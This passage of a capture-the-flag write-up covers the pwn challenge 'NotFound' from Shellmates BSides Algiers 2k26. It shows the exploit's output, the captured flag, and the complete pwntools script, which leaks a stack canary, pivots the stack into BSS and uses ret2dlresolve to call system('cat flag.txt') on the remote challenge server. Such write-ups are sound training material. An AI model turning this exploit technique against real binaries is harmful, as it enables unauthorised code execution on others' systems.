+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py
+[*] Sortie: b&#39;We lost our library. Can you find it?\n&gt; Not found.\nNot found.\nshellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}\n&#39;
+FLAG: shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}</code></pre></div>
+<p>You can see both <code>Not found.</code> lines: one after the initial overflow, one after returning to <code>0x401308</code> and reading the second stage. The flag then comes out of <code>cat flag.txt</code>.</p>
+<p>A practical detail when running the script: it uses <code>process('./chall', cwd='.')</code> in local mode and <code>ELF(.../chall)</code> for pwntools. So run it from <code>challenges/pwn/notfound/</code> (or adjust the path); the <code>chall</code> binary is extracted from <code>dist.zip</code>.</p>
+<h2 id="en-the-complete-script">The complete script</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">NotFound (pwn, id 58) — Shellmates BSides Algiers 2k26</span>
+
+<span class="sd">Aucune libc fournie : on utilise ret2dlresolve.</span>
+<span class="sd">Etapes :</span>
+<span class="sd"> 1) read(0, buf, 41) dans buf[40] : l&#39;octet 41 ecrase le 0x00 de poids faible</span>
+<span class="sd">    du canary. printf(&quot;Hello, %s&quot;, buf) depasse alors le canary et le fuit</span>
+<span class="sd">    (canary bytes 1..7). On retente si un octet nul/nouvelle ligne tronque le leak.</span>
+<span class="sd"> 2) Le 2e read(0, buf, 0x200) permet d&#39;ecraser canary + saved rbp + ret.</span>
+<span class="sd">    On restaure le canary, on met rbp = BSS+0x30 et on saute au milieu de vuln</span>
+<span class="sd">    (0x401308) qui fait read(0, rbp-0x30, 0x200) : cela lit notre 2e etage</span>
+<span class="sd">    directement dans la BSS (adresse fixe car binaire non-PIE).</span>
+<span class="sd"> 3) En fin de fonction, le canary BSS est verifie, puis leave;ret pivote la</span>
+<span class="sd">    pile dans la BSS. On y a place une chaine ROP ret2dlresolve qui resout</span>
+<span class="sd">    system et appelle system(&quot;cat flag.txt&quot;) — aucune libc requise.</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span><span class="o">,</span><span class="w"> </span><span class="nn">os</span><span class="o">,</span><span class="w"> </span><span class="nn">time</span><span class="o">,</span><span class="w"> </span><span class="nn">re</span>
+
+<span class="n">context</span><span class="o">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="s1">&#39;info&#39;</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span><span class="n">ELF</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">)),</span> <span class="s1">&#39;chall&#39;</span><span class="p">))</span>
+<span class="n">elf</span> <span class="o">=</span> <span class="n">context</span><span class="o">.</span><span class="n">binary</span>
+
+<span class="n">HOST</span> <span class="o">=</span> <span class="s2">&quot;pwn-notfound.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">PORT</span> <span class="o">=</span> <span class="mi">11407</span>
+
+<span class="n">BSS</span> <span class="o">=</span> <span class="mh">0x404800</span>          <span class="c1"># page .bss libre (binaire non-PIE)</span>
+<span class="n">FAKE</span> <span class="o">=</span> <span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x100</span>      <span class="c1"># emplacement des fausses structures ELF ret2dlresolve</span>
+<span class="n">POP_RDI</span> <span class="o">=</span> <span class="mh">0x4011d1</span>      <span class="c1"># pop rdi ; ret (fourni par la fonction gadgets())</span>
+<span class="n">PLT0</span> <span class="o">=</span> <span class="mh">0x401020</span>
+<span class="n">REENTER_READ</span> <span class="o">=</span> <span class="mh">0x401308</span> <span class="c1"># milieu de vuln: read(0, rbp-0x30, 0x200)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">attempt</span><span class="p">(</span><span class="n">local</span><span class="o">=</span><span class="kc">False</span><span class="p">):</span>
+    <span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">&#39;./chall&#39;</span><span class="p">,</span> <span class="n">cwd</span><span class="o">=</span><span class="s1">&#39;.&#39;</span><span class="p">)</span> <span class="k">if</span> <span class="n">local</span> <span class="k">else</span> <span class="n">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+
+    <span class="c1"># --- Etape 1 : leak du canary via l&#39;off-by-one sur son octet nul ---</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Name: &quot;</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="sa">b</span><span class="s2">&quot;B&quot;</span><span class="p">)</span>       <span class="c1"># 41 octets : &#39;B&#39; ecrase le LSB 0x00 du canary</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;Hello, &quot;</span><span class="p">)</span>
+    <span class="n">leak</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">&quot;</span><span class="p">)[:</span><span class="o">-</span><span class="mi">1</span><span class="p">]</span>
+    <span class="c1"># leak attendu: 40 &#39;A&#39; + &#39;B&#39; + 7 octets de canary + saved rbp...</span>
+    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">leak</span><span class="p">)</span> <span class="o">&lt;</span> <span class="mi">48</span><span class="p">:</span>
+        <span class="n">log</span><span class="o">.</span><span class="n">warning</span><span class="p">(</span><span class="s2">&quot;Leak trop court/octet nul dans le canary, on retente&quot;</span><span class="p">)</span>
+        <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+        <span class="k">return</span> <span class="kc">None</span>
+    <span class="n">canary</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span> <span class="o">+</span> <span class="n">leak</span><span class="p">[</span><span class="mi">41</span><span class="p">:</span><span class="mi">48</span><span class="p">]</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">success</span><span class="p">(</span><span class="s2">&quot;Canary: &quot;</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">u64</span><span class="p">(</span><span class="n">canary</span><span class="p">)))</span>
+
+    <span class="c1"># --- Etape 2 : 1er overflow -&gt; pivot rbp vers BSS et retour dans vuln ---</span>
+    <span class="n">stage1</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;A&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">BSS</span> <span class="o">+</span> <span class="mh">0x30</span><span class="p">)</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="n">REENTER_READ</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage1</span><span class="p">)</span>
+
+    <span class="c1"># --- Etape 3 : 2e etage lu dans la BSS + chaine ROP ret2dlresolve ---</span>
+    <span class="n">dl</span> <span class="o">=</span> <span class="n">Ret2dlresolvePayload</span><span class="p">(</span><span class="n">elf</span><span class="p">,</span> <span class="n">symbol</span><span class="o">=</span><span class="s2">&quot;system&quot;</span><span class="p">,</span> <span class="n">args</span><span class="o">=</span><span class="p">[</span><span class="s2">&quot;cat flag.txt&quot;</span><span class="p">],</span> <span class="n">data_addr</span><span class="o">=</span><span class="n">FAKE</span><span class="p">)</span>
+    <span class="n">cmd_addr</span> <span class="o">=</span> <span class="n">dl</span><span class="o">.</span><span class="n">real_args</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
+    <span class="n">chain</span> <span class="o">=</span> <span class="p">[</span><span class="n">POP_RDI</span><span class="p">,</span> <span class="n">cmd_addr</span><span class="p">,</span> <span class="n">PLT0</span><span class="p">,</span> <span class="n">dl</span><span class="o">.</span><span class="n">reloc_index</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+    <span class="n">stage2</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&quot;J&quot;</span> <span class="o">*</span> <span class="mi">40</span> <span class="o">+</span> <span class="n">canary</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">+</span> <span class="n">flat</span><span class="p">(</span><span class="n">chain</span><span class="p">)</span>
+    <span class="n">stage2</span> <span class="o">=</span> <span class="n">stage2</span><span class="o">.</span><span class="n">ljust</span><span class="p">(</span><span class="n">FAKE</span> <span class="o">-</span> <span class="n">BSS</span><span class="p">,</span> <span class="sa">b</span><span class="s2">&quot;</span><span class="se">\x00</span><span class="s2">&quot;</span><span class="p">)</span> <span class="o">+</span> <span class="n">dl</span><span class="o">.</span><span class="n">payload</span>
+    <span class="k">assert</span> <span class="nb">len</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span> <span class="o">&lt;=</span> <span class="mh">0x200</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span>
+
+    <span class="n">out</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvrepeat</span><span class="p">(</span><span class="mi">3</span><span class="p">)</span>
+    <span class="n">p</span><span class="o">.</span><span class="n">close</span><span class="p">()</span>
+    <span class="n">log</span><span class="o">.</span><span class="n">info</span><span class="p">(</span><span class="s2">&quot;Sortie: </span><span class="si">%r</span><span class="s2">&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">rb</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">return</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+    <span class="k">return</span> <span class="kc">None</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">local</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="ow">and</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;local&quot;</span>
+    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">10</span><span class="p">):</span>
+        <span class="n">flag</span> <span class="o">=</span> <span class="n">attempt</span><span class="p">(</span><span class="n">local</span><span class="p">)</span>
+        <span class="k">if</span> <span class="n">flag</span><span class="p">:</span>
+            <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;FLAG:&quot;</span><span class="p">,</span> <span class="n">flag</span><span class="p">)</span>
+            <span class="k">return</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;Echec apres plusieurs tentatives&quot;</span><span class="p">)</span>
+    <span class="n">sys</span><span class="o">.</span><span class="n">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="en-the-flag">The flag</h2>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{m1r4g3_l1bc_sp0tt3d_by_1ts_l4st_n1bbl3s}</code></pre></div>
       </div>
 
       <div class="article-end">
